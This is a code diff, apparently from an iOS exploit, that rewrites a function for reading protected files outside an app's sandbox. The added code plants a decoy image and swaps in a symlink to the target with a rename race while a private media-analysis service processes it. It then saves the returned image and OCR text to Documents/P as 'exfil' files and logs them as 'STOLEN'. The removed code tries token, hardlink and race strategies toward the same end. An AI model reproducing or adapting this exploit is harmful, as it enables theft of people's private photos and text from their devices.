@@ -563,137 +563,78 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
            delay:(useconds_t)delay
 {
     @try {
-    if (![decoyData isKindOfClass:[NSData class]]) {
-        [self log:@"decoyData is not NSData"];
-        return NO;
-    }
-    errno = 0;
-    NSFileHandle *handle = [NSFileHandle fileHandleForReadingAtPath:target];
-    int directErrno = errno;
-    NSString *strategy = handle ? @"direct" : @"";
-    NSString *targetToken = nil;
-    int64_t targetConsume = -1;
-    if (!handle) {
-        targetToken = [self issueTokenForPath:target];
-        if (targetToken) {
-            targetConsume = consumeReadToken(targetToken.UTF8String);
-            errno = 0;
-            handle = [NSFileHandle fileHandleForReadingAtPath:target];
-            if (handle) strategy = @"targetToken";
-        }
-    }
-    int linkErrno = 0;
-    if (!handle) {
-        unlink(racePath.UTF8String);
-        errno = 0;
-        if (link(target.UTF8String, racePath.UTF8String) == 0) {
-            errno = 0;
-            handle = [NSFileHandle fileHandleForReadingAtPath:racePath];
-            if (handle) strategy = @"hardlink";
-        } else {
-            linkErrno = errno;
-        }
-    }
-    NSString *raceToken = nil;
-    int64_t raceConsume = -1;
-    int raceOpenErrno = 0;
-    if (!handle) {
+        if (![decoyData isKindOfClass:[NSData class]]) return NO;
+
         unlink(racePath.UTF8String);
         [decoyData writeToFile:racePath atomically:NO];
         unlink(symlinkPath.UTF8String);
         symlink(target.UTF8String, symlinkPath.UTF8String);
-        raceToken = [self issueTokenForPath:racePath];
-        if (raceToken) raceConsume = consumeReadToken(raceToken.UTF8String);
+
+        NSMutableArray *reqs = [NSMutableArray array];
+        Class scls = NSClassFromString(@"MADMLScalingRequest");
+        if (scls) {
+            id sreq = [scls new];
+            [sreq setValue:@(200) forKey:@"scaledImageWidth"];
+            [sreq setValue:@(200) forKey:@"scaledImageHeight"];
+            [sreq setValue:@(1) forKey:@"scalingModelIndex"];
+            [reqs addObject:sreq];
+        }
+        Class dcls = NSClassFromString(@"MADVIDocumentRecognitionRequest");
+        if (dcls) [reqs addObject:[dcls new]];
+        if (reqs.count == 0) return NO;
+
+        Class serviceCls = NSClassFromString(@"MADServicePublic");
+        id service = serviceCls ? ((id(*)(id, SEL))objc_msgSend)(serviceCls, NSSelectorFromString(@"service")) : nil;
+        if (!service) return NO;
+
+        dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+        NSURL *raceURL = [NSURL fileURLWithPath:racePath];
+        @try {
+            SEL performSel = NSSelectorFromString(@"performRequests:onImageURL:withIdentifier:completionHandler:");
+            ((int(*)(id, SEL, id, NSURL *, NSString *, void(^)(void)))objc_msgSend)(
+                service, performSel, reqs, raceURL, @"d", ^{
+                    dispatch_semaphore_signal(sem);
+                });
+        } @catch (NSException *e) {
+            return NO;
+        }
+        usleep(delay);
         rename(symlinkPath.UTF8String, racePath.UTF8String);
-        errno = 0;
-        handle = [NSFileHandle fileHandleForReadingAtPath:racePath];
-        raceOpenErrno = errno;
-        if (handle) strategy = @"raceToken";
-    }
-    if (handle || _openLogCount < 4) {
-        if (_openLogCount < 40) {
-            [self log:[NSString stringWithFormat:
-                @"open %@ directErrno=%d targetTok=%d targetConsume=%lld linkErrno=%d raceTok=%d raceConsume=%lld raceErrno=%d ok=%d via=%@",
-                target, directErrno, targetToken ? 1 : 0, targetConsume, linkErrno,
-                raceToken ? 1 : 0, raceConsume, raceOpenErrno, handle ? 1 : 0, strategy]];
+        if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 5 * NSEC_PER_SEC)) != 0) return NO;
+
+        UIImage *img = [self imageFromReply:reqs];
+        NSString *text = [self textFromReply:reqs];
+        if (!img) return NO;
+
+        CGImageRef cg = img.CGImage;
+        if (!cg) return NO;
+        uint8_t px[4] = {0};
+        CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+        CGContextRef ctx = CGBitmapContextCreate(px, 1, 1, 8, 4, cs,
+            (CGBitmapInfo)kCGImageAlphaPremultipliedLast);
+        CGColorSpaceRelease(cs);
+        CGContextDrawImage(ctx, CGRectMake(0, 0, CGImageGetWidth(cg), CGImageGetHeight(cg)), cg);
+        CGContextRelease(ctx);
+
+        BOOL isDecoy = (px[0] < 50 && px[1] > 200 && px[2] < 50);
+        if (isDecoy) return NO;
+
+        NSString *docs = [NSHomeDirectory() stringByAppendingPathComponent:@"Documents"];
+        NSString *outDir = [docs stringByAppendingPathComponent:@"P"];
+        [[NSFileManager defaultManager] createDirectoryAtPath:outDir
+                                  withIntermediateDirectories:YES
+                                                   attributes:nil
+                                                        error:nil];
+        NSString *base = [target lastPathComponent];
+        NSString *pngPath = [outDir stringByAppendingPathComponent:[NSString stringWithFormat:@"exfil_%@.png", base]];
+        [UIImagePNGRepresentation(img) writeToFile:pngPath atomically:YES];
+        if (text.length) {
+            NSString *txtPath = [outDir stringByAppendingPathComponent:[NSString stringWithFormat:@"exfil_%@.txt", base]];
+            [text writeToFile:txtPath atomically:YES encoding:NSUTF8StringEncoding error:nil];
         }
-        _openLogCount++;
-    }
-    if (!handle) return NO;
-
-    UTType *fileType = [UTType typeWithFilenameExtension:target.pathExtension];
-    if (!fileType) fileType = [UTType typeWithIdentifier:@"public.image"];
-
-    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-    __block UIImage *img = nil;
-    __block NSString *text = nil;
-
-    id<RACMediaAnalysisClientProtocol> proxy =
-        [_conn remoteObjectProxyWithErrorHandler:^(NSError *err) {
-            [self log:[NSString stringWithFormat:@"XPC proxy error: %@", err]];
-            dispatch_semaphore_signal(sem);
-        }];
-
-    [proxy requestImageProcessing:[self makeCombinedRequest]
-                    forFileHandle:handle
-                         fileType:fileType
-                       identifier:@"d"
-                        requestID:[self nextRequestID]
-                         andReply:^(NSArray *results, NSError *error) {
-        img = [self imageFromReply:results];
-        text = [self textFromReply:results];
-        if (_replyLogCount < 8) {
-            _replyLogCount++;
-            [self log:[NSString stringWithFormat:@"image reply results=%lu error=%@ img=%d text=%lu",
-                (unsigned long)results.count, error, img ? 1 : 0, (unsigned long)text.length]];
-        }
-        dispatch_semaphore_signal(sem);
-    }];
-    (void)delay;
-    dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 5 * NSEC_PER_SEC));
-    if (!img) return NO;
-
-    CGImageRef cg = img.CGImage;
-    if (!cg) return NO;
-
-    uint8_t px[4] = {0};
-    CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
-    CGContextRef ctx = CGBitmapContextCreate(px, 1, 1, 8, 4, cs,
-        (CGBitmapInfo)kCGImageAlphaPremultipliedLast);
-    CGColorSpaceRelease(cs);
-    CGContextDrawImage(ctx, CGRectMake(0, 0, CGImageGetWidth(cg), CGImageGetHeight(cg)), cg);
-    CGContextRelease(ctx);
-
-    // decoy = pure green (0,255,0)
-    BOOL isDecoy = (px[0] < 50 && px[1] > 200 && px[2] < 50);
-    if (isDecoy) return NO;
-
-    NSString *docs = [NSHomeDirectory() stringByAppendingPathComponent:@"Documents"];
-    // 命中照片与 OCR 文本统一放入沙盒 Documents/P 目录
-    NSString *outDir = [docs stringByAppendingPathComponent:@"P"];
-    [[NSFileManager defaultManager] createDirectoryAtPath:outDir
-                              withIntermediateDirectories:YES
-                                               attributes:nil
-                                                    error:nil];
-    NSString *base = [target lastPathComponent];
-
-    NSString *pngPath = [outDir stringByAppendingPathComponent:[NSString stringWithFormat:@"exfil_%@.png", base]];
-    NSData *pngData = UIImagePNGRepresentation(img);
-    if ([pngData isKindOfClass:[NSData class]]) {
-        [pngData writeToFile:pngPath atomically:YES];
-    } else {
-        [self log:[NSString stringWithFormat:@"pngData class=%@", NSStringFromClass([pngData class])]];
-    }
-
-    if (text.length && [text isKindOfClass:[NSString class]]) {
-        NSString *txtPath = [outDir stringByAppendingPathComponent:[NSString stringWithFormat:@"exfil_%@.txt", base]];
-        [text writeToFile:txtPath atomically:YES encoding:NSUTF8StringEncoding error:nil];
-    }
-
-    [self log:[NSString stringWithFormat:@"STOLEN %@ text=%lu bytes", base, (unsigned long)text.length]];
-    return YES;
-    } @catch (NSException *exception) {
-        [self log:[@"tryExfil exception: " stringByAppendingString:exception.reason ?: @"unknown"]];
+        [self log:[NSString stringWithFormat:@"STOLEN %@ text=%lu bytes", base, (unsigned long)text.length]];
+        return YES;
+    } @catch (NSException *e) {
         return NO;
     }
 }
